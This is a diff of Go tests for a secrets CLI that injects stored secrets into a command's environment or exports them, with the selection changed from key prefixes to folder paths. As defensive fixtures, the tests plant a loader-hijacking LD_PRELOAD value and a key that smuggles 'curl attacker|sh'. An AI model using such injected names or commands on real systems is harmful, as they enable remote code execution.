@@ -37,24 +37,29 @@ func envValue(env []string, name string) (string, bool) {
 	return "", false
 }
 
-func seedSecrets(t *testing.T, values map[string][]string) {
+// seedSecrets fills prod with the folders of the reference homelab: two
+// levels under /jellyfin, a shared folder and one nobody asks for.
+func seedSecrets(t *testing.T, st *store) {
 	t.Helper()
-	values["jellyfin/DB_PASSWORD"] = []string{"jf-db"}
-	values["jellyfin/API_KEY"] = []string{"jf api"}
-	values["shared/TZ"] = []string{"UTC"}
-	values["homeassistant/TOKEN"] = []string{"ha-tok"}
+	st.put(at("prod", "/jellyfin", "API_KEY"), "jf api")
+	st.put(at("prod", "/jellyfin/db", "PASSWORD"), "jf-db")
+	st.put(at("prod", "/shared", "TZ"), "UTC")
+	st.put(at("prod", "/homeassistant", "TOKEN"), "ha-tok")
 }
 
 func TestRunInjectsSecretsAndExecs(t *testing.T) {
-	srv, values := secretsServer(t)
+	srv, st := secretsServer(t)
 	isolate(t)
-	seedSecrets(t, values)
+	seedSecrets(t, st)
 	loginAs(t, srv.URL, "tok-1")
+	t.Setenv(envProject, "homelab")
 	t.Setenv("TZ", "host-tz")
 	t.Setenv("HEARTHKEY_TOKEN", "tok-1")
 
+	// The reference invocation: a folder and everything under it, named by
+	// the key alone.
 	got := captureExec(t)
-	out, err := run(t, "", "run", "--prefix", "jellyfin/", "--prefix", "shared/", "--", "sh", "-c", "echo hi")
+	out, err := run(t, "", "run", "-e", "prod", "--path", "/jellyfin", "--path", "/shared", "-r", "--", "sh", "-c", "echo hi")
 	if err != nil {
 		t.Fatalf("run: %v\n%s", err, out)
 	}
@@ -64,16 +69,13 @@ func TestRunInjectsSecretsAndExecs(t *testing.T) {
 	if !strings.HasSuffix(got.path, "/sh") || strings.Join(got.argv, " ") != "sh -c echo hi" {
 		t.Fatalf("exec %q %v", got.path, got.argv)
 	}
-	for name, want := range map[string]string{"DB_PASSWORD": "jf-db", "API_KEY": "jf api", "TZ": "UTC"} {
+	for name, want := range map[string]string{"PASSWORD": "jf-db", "API_KEY": "jf api", "TZ": "UTC"} {
 		if v, ok := envValue(got.env, name); !ok || v != want {
 			t.Errorf("%s = %q (%v), want %q", name, v, ok, want)
 		}
 	}
 	if _, ok := envValue(got.env, "TOKEN"); ok {
-		t.Fatal("secret outside the prefixes was injected")
-	}
-	if _, ok := envValue(got.env, "homeassistant_TOKEN"); ok {
-		t.Fatal("secret outside the prefixes was injected under its full name")
+		t.Fatal("a secret outside the selected folders was injected")
 	}
 	if v, _ := envValue(got.env, "PATH"); v != os.Getenv("PATH") {
 		t.Fatal("the existing environment was not passed through")
@@ -88,89 +90,137 @@ func TestRunInjectsSecretsAndExecs(t *testing.T) {
 		t.Fatalf("TZ appears %d times", tz)
 	}
 
-	// Flags after the command belong to the command, with or without "--".
+	// Without -r, only the folder itself.
 	got = captureExec(t)
-	if _, err := run(t, "", "run", "--prefix", "jellyfin/", "printenv", "--null", "DB_PASSWORD"); err != nil {
+	if _, err := run(t, "", "run", "-e", "prod", "--path", "/jellyfin", "--", "true"); err != nil {
 		t.Fatal(err)
 	}
-	if strings.Join(got.argv, " ") != "printenv --null DB_PASSWORD" {
+	if _, ok := envValue(got.env, "PASSWORD"); ok {
+		t.Fatal("a secret below the folder was injected without -r")
+	}
+	if v, _ := envValue(got.env, "API_KEY"); v != "jf api" {
+		t.Fatalf("env %v", got.env)
+	}
+
+	// Flags after the command belong to the command, with or without "--".
+	got = captureExec(t)
+	if _, err := run(t, "", "run", "-e", "prod", "--path", "/jellyfin", "printenv", "--null", "API_KEY"); err != nil {
+		t.Fatal(err)
+	}
+	if strings.Join(got.argv, " ") != "printenv --null API_KEY" {
 		t.Fatalf("argv %v", got.argv)
 	}
 
 	// No matches warns but still starts the command.
 	got = captureExec(t)
-	out, err = run(t, "", "run", "--prefix", "nothing/", "--", "true")
+	out, err = run(t, "", "run", "-e", "prod", "--path", "/nothing", "--", "true")
 	if err != nil || !strings.Contains(out, "no secrets matched") || got.argv == nil {
 		t.Fatalf("no matches: %v %q %v", err, out, got.argv)
 	}
-	if _, err := run(t, "", "run", "--", "no-such-command-xyz"); err == nil {
+	if _, err := run(t, "", "run", "-e", "prod", "--", "no-such-command-xyz"); err == nil {
 		t.Fatal("missing command accepted")
 	}
-	if _, err := run(t, "", "run"); err == nil {
+	if _, err := run(t, "", "run", "-e", "prod"); err == nil {
 		t.Fatal("run without a command accepted")
+	}
+}
+
+// Two folders that supply the same name: the later --path wins and the
+// warning names the key, for run and export alike.
+func TestRunLaterPathWinsAName(t *testing.T) {
+	srv, st := secretsServer(t)
+	isolate(t)
+	st.put(at("prod", "/jellyfin", "TZ"), "Europe/Berlin")
+	st.put(at("prod", "/shared", "TZ"), "UTC")
+	loginAs(t, srv.URL, "tok-1")
+	t.Setenv(envProject, "homelab")
+	t.Setenv(envEnvironment, "prod")
+
+	got := captureExec(t)
+	out, err := run(t, "", "run", "--path", "/jellyfin", "--path", "/shared", "--", "true")
+	if err != nil {
+		t.Fatalf("run: %v\n%s", err, out)
+	}
+	if v, _ := envValue(got.env, "TZ"); v != "UTC" {
+		t.Fatalf("TZ = %q, want the later --path", v)
+	}
+	if !strings.Contains(out, "Warning: /jellyfin/TZ not injected: /shared/TZ takes the name TZ") {
+		t.Fatalf("no warning naming the key:\n%s", out)
+	}
+	// Reversing the flags reverses the winner.
+	got = captureExec(t)
+	if _, err := run(t, "", "run", "--path", "/shared", "--path", "/jellyfin", "--", "true"); err != nil {
+		t.Fatal(err)
+	}
+	if v, _ := envValue(got.env, "TZ"); v != "Europe/Berlin" {
+		t.Fatalf("TZ = %q, want the later --path", v)
+	}
+	// Two folders reached by one -r have no later path to decide, so the
+	// clash is an error rather than a coin toss.
+	if _, err := run(t, "", "run", "--path", "/", "-r", "--", "true"); err == nil || !strings.Contains(err.Error(), "both become TZ") {
+		t.Fatalf("clash under one path: %v", err)
 	}
 }
 
 // A secret named for the session is left out with a warning; one named for
 // the loader stops the command, for run and export alike.
 func TestRunAndExportFilterNames(t *testing.T) {
-	srv, values := secretsServer(t)
+	srv, st := secretsServer(t)
 	isolate(t)
-	seedSecrets(t, values)
-	values["jellyfin/HOME"] = []string{"/nowhere"}
-	values["jellyfin/LC_ALL"] = []string{"C"}
+	seedSecrets(t, st)
+	st.put(at("prod", "/jellyfin", "HOME"), "/nowhere")
+	st.put(at("prod", "/jellyfin", "LC_ALL"), "C")
 	loginAs(t, srv.URL, "tok-1")
+	t.Setenv(envProject, "homelab")
+	t.Setenv(envEnvironment, "prod")
 
 	got := captureExec(t)
-	out, err := run(t, "", "run", "--prefix", "jellyfin/", "--", "true")
+	out, err := run(t, "", "run", "--path", "/jellyfin", "--", "true")
 	if err != nil || got.argv == nil {
 		t.Fatalf("run with session names: %v %q", err, out)
 	}
-	if !strings.Contains(out, "Warning: jellyfin/HOME not injected: HOME belongs to the session") || !strings.Contains(out, "jellyfin/LC_ALL not injected") {
+	if !strings.Contains(out, "Warning: /jellyfin/HOME not injected: HOME belongs to the session") || !strings.Contains(out, "/jellyfin/LC_ALL not injected") {
 		t.Fatalf("no warning: %q", out)
 	}
 	if v, _ := envValue(got.env, "HOME"); v != os.Getenv("HOME") {
 		t.Fatalf("HOME was overridden: %q", v)
 	}
-	if v, ok := envValue(got.env, "DB_PASSWORD"); !ok || v != "jf-db" {
+	if v, ok := envValue(got.env, "API_KEY"); !ok || v != "jf api" {
 		t.Fatal("the other secrets were not injected")
 	}
-	out, err = run(t, "", "export", "--prefix", "jellyfin/")
-	if err != nil || out != "Warning: jellyfin/HOME not injected: HOME belongs to the session, not the command\nWarning: jellyfin/LC_ALL not injected: LC_ALL belongs to the session, not the command\nAPI_KEY='jf api'\nDB_PASSWORD=jf-db\n" {
+	out, err = run(t, "", "export", "--path", "/jellyfin")
+	if err != nil || out != "Warning: /jellyfin/HOME not injected: HOME belongs to the session, not the command\nWarning: /jellyfin/LC_ALL not injected: LC_ALL belongs to the session, not the command\nAPI_KEY='jf api'\n" {
 		t.Fatalf("export with session names: %v %q", err, out)
 	}
-	// Without the prefix the same keys are ordinary names.
-	out, err = run(t, "", "export", "--format", "json")
-	if err != nil || !strings.Contains(out, `"jellyfin_HOME": "/nowhere"`) || strings.Contains(out, "Warning") {
-		t.Fatalf("unprefixed: %v %q", err, out)
-	}
 
-	values["jellyfin/LD_PRELOAD"] = []string{"/tmp/evil.so"}
-	values["shared/X=1; curl attacker|sh #"] = []string{"y"}
+	st.put(at("prod", "/jellyfin", "LD_PRELOAD"), "/tmp/evil.so")
+	st.put(at("prod", "/shared", "X=1; curl attacker|sh #"), "y")
 	got = captureExec(t)
-	out, err = run(t, "", "run", "--prefix", "jellyfin/", "--", "true")
-	if err == nil || !strings.Contains(err.Error(), "jellyfin/LD_PRELOAD becomes LD_PRELOAD, which would change how the command loads code") || got.argv != nil {
+	out, err = run(t, "", "run", "--path", "/jellyfin", "--", "true")
+	if err == nil || !strings.Contains(err.Error(), "/jellyfin/LD_PRELOAD becomes LD_PRELOAD, which would change how the command loads code") || got.argv != nil {
 		t.Fatalf("loader name: %v %q %v", err, out, got.argv)
 	}
-	out, err = run(t, "", "export", "--prefix", "shared/", "--format", "shell")
+	out, err = run(t, "", "export", "--path", "/shared", "--format", "shell")
 	if err == nil || !strings.Contains(err.Error(), "is not a valid variable name") || out != "" {
 		t.Fatalf("hostile key: %v %q", err, out)
 	}
 }
 
 func TestRunWithMachineIdentity(t *testing.T) {
-	srv, values := secretsServer(t)
+	srv, st := secretsServer(t)
 	isolate(t)
-	seedSecrets(t, values)
+	seedSecrets(t, st)
 	t.Setenv("HEARTHKEY_SERVER", srv.URL)
+	t.Setenv(envProject, "homelab")
+	t.Setenv(envEnvironment, "prod")
 	t.Setenv("HEARTHKEY_CLIENT_ID", "cid-1")
 	t.Setenv("HEARTHKEY_CLIENT_SECRET", "csec-1")
 
 	got := captureExec(t)
-	if out, err := run(t, "", "run", "--prefix", "jellyfin/", "--", "true"); err != nil {
+	if out, err := run(t, "", "run", "--path", "/jellyfin", "-r", "--", "true"); err != nil {
 		t.Fatalf("run as identity: %v\n%s", err, out)
 	}
-	if v, _ := envValue(got.env, "DB_PASSWORD"); v != "jf-db" {
+	if v, _ := envValue(got.env, "PASSWORD"); v != "jf-db" {
 		t.Fatalf("env %v", got.env)
 	}
 	for _, name := range []string{"HEARTHKEY_CLIENT_ID", "HEARTHKEY_CLIENT_SECRET"} {
@@ -208,33 +258,35 @@ func TestRunWithMachineIdentity(t *testing.T) {
 }
 
 func TestExport(t *testing.T) {
-	srv, values := secretsServer(t)
+	srv, st := secretsServer(t)
 	isolate(t)
-	seedSecrets(t, values)
+	seedSecrets(t, st)
 	loginAs(t, srv.URL, "tok-1")
+	t.Setenv(envProject, "homelab")
+	t.Setenv(envEnvironment, "prod")
 
-	out, err := run(t, "", "export", "--prefix", "jellyfin/", "--prefix", "shared/")
-	if err != nil || out != "API_KEY='jf api'\nDB_PASSWORD=jf-db\nTZ=UTC\n" {
+	out, err := run(t, "", "export", "--path", "/jellyfin", "-r", "--path", "/shared")
+	if err != nil || out != "API_KEY='jf api'\nPASSWORD=jf-db\nTZ=UTC\n" {
 		t.Fatalf("dotenv: %v %q", err, out)
 	}
-	out, err = run(t, "", "export", "--prefix", "jellyfin/", "--format", "shell")
-	if err != nil || out != "export API_KEY='jf api'\nexport DB_PASSWORD='jf-db'\n" {
+	out, err = run(t, "", "export", "--path", "jellyfin", "-r", "--format", "shell")
+	if err != nil || out != "export API_KEY='jf api'\nexport PASSWORD='jf-db'\n" {
 		t.Fatalf("shell: %v %q", err, out)
 	}
-	out, err = run(t, "", "export", "--format", "JSON")
+	out, err = run(t, "", "export", "-r", "--format", "JSON")
 	if err != nil {
 		t.Fatal(err)
 	}
 	var m map[string]string
-	if err := json.Unmarshal([]byte(out), &m); err != nil || len(m) != 4 || m["homeassistant_TOKEN"] != "ha-tok" || m["jellyfin_API_KEY"] != "jf api" {
+	if err := json.Unmarshal([]byte(out), &m); err != nil || len(m) != 4 || m["TOKEN"] != "ha-tok" || m["API_KEY"] != "jf api" {
 		t.Fatalf("json: %v %q", err, out)
 	}
-	out, err = run(t, "", "export", "--prefix", "shared/", "--format", "yaml")
+	out, err = run(t, "", "export", "--path", "/shared", "--format", "yaml")
 	if err != nil || out != "TZ: \"UTC\"\n" {
 		t.Fatalf("yaml: %v %q", err, out)
 	}
-	out, err = run(t, "", "export", "--prefix", "jellyfin/", "--format", "ini")
-	if err != nil || out != "API_KEY = jf api\nDB_PASSWORD = jf-db\n" {
+	out, err = run(t, "", "export", "--path", "/jellyfin", "-r", "--format", "ini")
+	if err != nil || out != "API_KEY = jf api\nPASSWORD = jf-db\n" {
 		t.Fatalf("ini: %v %q", err, out)
 	}
 	if _, err := run(t, "", "export", "--format", "toml"); err == nil || !strings.Contains(err.Error(), "unknown format") {
@@ -247,12 +299,12 @@ func TestExport(t *testing.T) {
 	if err := os.WriteFile(file, []byte("OLD=1\n"), 0o644); err != nil { //nolint:gosec // deliberately loose so the rewrite is seen to tighten it
 		t.Fatal(err)
 	}
-	out, err = run(t, "", "export", "--prefix", "jellyfin/", "--output", file)
+	out, err = run(t, "", "export", "--path", "/jellyfin", "-r", "--output", file)
 	if err != nil || out != "" {
 		t.Fatalf("to file: %v %q", err, out)
 	}
 	data, err := os.ReadFile(file) //nolint:gosec // temp file
-	if err != nil || string(data) != "API_KEY='jf api'\nDB_PASSWORD=jf-db\n" {
+	if err != nil || string(data) != "API_KEY='jf api'\nPASSWORD=jf-db\n" {
 		t.Fatalf("file: %v %q", err, data)
 	}
 	if info, _ := os.Stat(file); info.Mode().Perm() != 0o600 {
@@ -262,7 +314,7 @@ func TestExport(t *testing.T) {
 		t.Fatalf("temp file left behind: %v", entries)
 	}
 	// -o is the file for export, not the global output format.
-	if _, err := run(t, "", "export", "--prefix", "shared/", "-o", dir+"/tz.env"); err != nil {
+	if _, err := run(t, "", "export", "--path", "/shared", "-o", dir+"/tz.env"); err != nil {
 		t.Fatal(err)
 	}
 	if data, _ := os.ReadFile(dir + "/tz.env"); string(data) != "TZ=UTC\n" { //nolint:gosec // temp file
